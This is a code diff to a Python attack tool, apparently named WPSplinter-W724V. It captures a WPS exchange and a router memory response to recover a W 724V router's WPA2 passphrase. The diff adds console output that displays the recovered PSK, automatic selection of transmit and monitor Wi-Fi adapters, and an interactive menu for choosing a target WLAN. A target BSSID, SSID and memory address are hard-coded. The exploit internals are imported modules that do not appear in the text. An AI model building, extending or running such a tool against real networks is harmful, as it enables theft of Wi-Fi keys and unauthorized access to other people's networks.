@@ -5,23 +5,30 @@ from __future__ import annotations
 
 import argparse
 import asyncio
+import io
 import json
 import uuid
+from contextlib import redirect_stderr, redirect_stdout
 from datetime import datetime, timezone
 from pathlib import Path
 
+import wifit3
+from rich.panel import Panel
+from rich.text import Text
 from wifit3.device.manager import wlan_ifaces
 
 import capture_live_pcap
+from capture_live_pcap import select_pair
 from portable_core import application_dir, finalize_capture
 
 
 DEFAULT_BSSID = "58:2a:f7:da:51:83"
 DEFAULT_SSID = "WLAN-8YUCCZ"
 DEFAULT_ADDRESS = 0x0044D158
+WIFIT3_BUILD_COMMIT = "52203a56cd902ac1fe40a65af8168ebfe3a29be5"
 
 
-async def execute(args: argparse.Namespace) -> int:
+async def execute(args: argparse.Namespace, console=None) -> int:
     base = application_dir()
     run_id = datetime.now(timezone.utc).strftime("%Y%m%d-%H%M%SZ-") + uuid.uuid4().hex[:6]
     run_dir = base / "runs" / run_id
@@ -47,23 +54,53 @@ async def execute(args: argparse.Namespace) -> int:
         out=pcap, raw_out=raw,
     )
     try:
-        status = await capture_live_pcap.run(capture_args)
+        if console is None:
+            status = await capture_live_pcap.run(capture_args)
+        else:
+            session_log = io.StringIO()
+            try:
+                with console.status("[magenta]Capturing the WPS exchange and memory response...[/]",
+                                    spinner="dots12"):
+                    with redirect_stdout(session_log), redirect_stderr(session_log):
+                        status = await capture_live_pcap.run(capture_args)
+            finally:
+                (run_dir / "session.log").write_text(session_log.getvalue(), encoding="utf-8")
         if status != 0:
             report["status"] = "capture_failed"
-            print("No verified memory response; psk.txt was not updated.")
+            message = "No verified memory response; psk.txt was not updated."
+            console.print(f"[bold red]{message}[/]") if console else print(message)
             return 1
-        result = finalize_capture(raw, pcap, psk, args.bssid)
+        if console is None:
+            result = finalize_capture(raw, pcap, psk, args.bssid)
+        else:
+            with console.status("[cyan]Checking the live PCAP and decoding the PSK...[/]",
+                                spinner="dots12"):
+                result = finalize_capture(raw, pcap, psk, args.bssid)
         report.update({key: value for key, value in result.items() if key != "psk"})
         report["psk_characters"] = len(result["psk"])
         report["status"] = "success"
-        print(f"PSK saved to {psk}")
-        print(f"Live evidence saved to {run_dir}")
+        if console is None:
+            print(f"Recovered PSK: {result['psk']}")
+            print(f"PSK saved to {psk}")
+            print(f"Live evidence saved to {run_dir}")
+        else:
+            key_line = Text.assemble(("PSK  ", "bold green"),
+                                     (result["psk"], "bold white"))
+            console.print(Panel(key_line, title="[bold green]RECOVERED[/]",
+                                border_style="bright_green"))
+            console.print(f"[green]Saved:[/] {psk}")
+            console.print(f"[green]Evidence:[/] {run_dir}")
         return 0
     except Exception as exc:
         report["status"] = "error"
         report["error"] = str(exc)
-        print(f"Experiment failed: {exc}")
-        print("psk.txt was not updated.")
+        if console is None:
+            print(f"Experiment failed: {exc}")
+            print("psk.txt was not updated.")
+        else:
+            console.print(f"[bold red]Experiment failed:[/] {exc}")
+            console.print("[yellow]psk.txt was not updated.[/]")
+            console.print(f"[yellow]Run details:[/] {run_dir}")
         return 1
     finally:
         report["finished_at_utc"] = datetime.now(timezone.utc).isoformat()
@@ -72,13 +109,17 @@ async def execute(args: argparse.Namespace) -> int:
 
 def self_test() -> int:
     cards = wlan_ifaces()
+    print(f"wifit3 {wifit3.__version__} (build: {WIFIT3_BUILD_COMMIT[:8]})")
     print("Supported USB Wi-Fi adapters:")
     for card in cards:
-        print(f"  {card.name}: {card.description}")
-    if len(cards) < 2:
-        print("Two distinct supported USB adapters are required for live PCAP capture.")
+        support = card.driver.FAKE_MAC.value
+        print(f"  {card.name}: {card.description} [active monitor: {support}]")
+    try:
+        transmitter, monitor = select_pair(cards, "auto", "auto", channel=1)
+    except ValueError as exc:
+        print(f"No automatic WPS/PCAP pair: {exc}")
         return 1
-    print("Ready for a one-click run against the configured W 724V profile.")
+    print(f"Automatic pair on channel 1: {transmitter.name} TX, {monitor.name} capture")
     return 0
 
 
@@ -108,20 +149,26 @@ def recover_existing_run(run_dir: Path, bssid: str) -> int:
 
 def main() -> int:
     parser = argparse.ArgumentParser(description=__doc__)
+    parser.add_argument("--version", action="version",
+                        version=f"WPSplinter-W724V / wifit3 {wifit3.__version__} "
+                                f"(upstream {WIFIT3_BUILD_COMMIT[:8]})")
     parser.add_argument("--ssid", default=DEFAULT_SSID)
     parser.add_argument("--bssid", default=DEFAULT_BSSID)
     parser.add_argument("--channel", type=int, default=1)
     parser.add_argument("--address", type=lambda text: int(text, 0), default=DEFAULT_ADDRESS)
     parser.add_argument("--length", type=int, default=768,
                         help="read enough memory for a 63-byte WPA2 passphrase")
-    parser.add_argument("--capture-card", default="wlan1")
-    parser.add_argument("--transmit-card", default="wlan0")
+    parser.add_argument("--capture-card", default="auto")
+    parser.add_argument("--transmit-card", default="auto")
     parser.add_argument("--wait", type=float, default=8.0)
     parser.add_argument("--pre-roll", type=float, default=2.0)
     parser.add_argument("--post-roll", type=float, default=2.0)
     parser.add_argument("--self-test", action="store_true", help="list adapters without radio traffic")
     parser.add_argument("--recover-run", type=Path,
                         help="verify an existing run and write psk.txt without radio traffic")
+    parser.add_argument("--no-menu", action="store_true", help="run without WLAN selection")
+    parser.add_argument("--menu-preview", action="store_true",
+                        help="scan, select and confirm a WLAN without transmitting")
     parser.add_argument("--no-pause", action="store_true", help="exit without waiting for Enter")
     args = parser.parse_args()
     if not 537 <= args.length <= 1398:
@@ -131,7 +178,11 @@ def main() -> int:
             return self_test()
         if args.recover_run:
             return recover_existing_run(args.recover_run, args.bssid)
-        return asyncio.run(execute(args))
+        if args.no_menu:
+            return asyncio.run(execute(args))
+        from interactive_menu import run_menu
+
+        return asyncio.run(run_menu(args))
     finally:
         if not args.self_test and not args.no_pause:
             try:
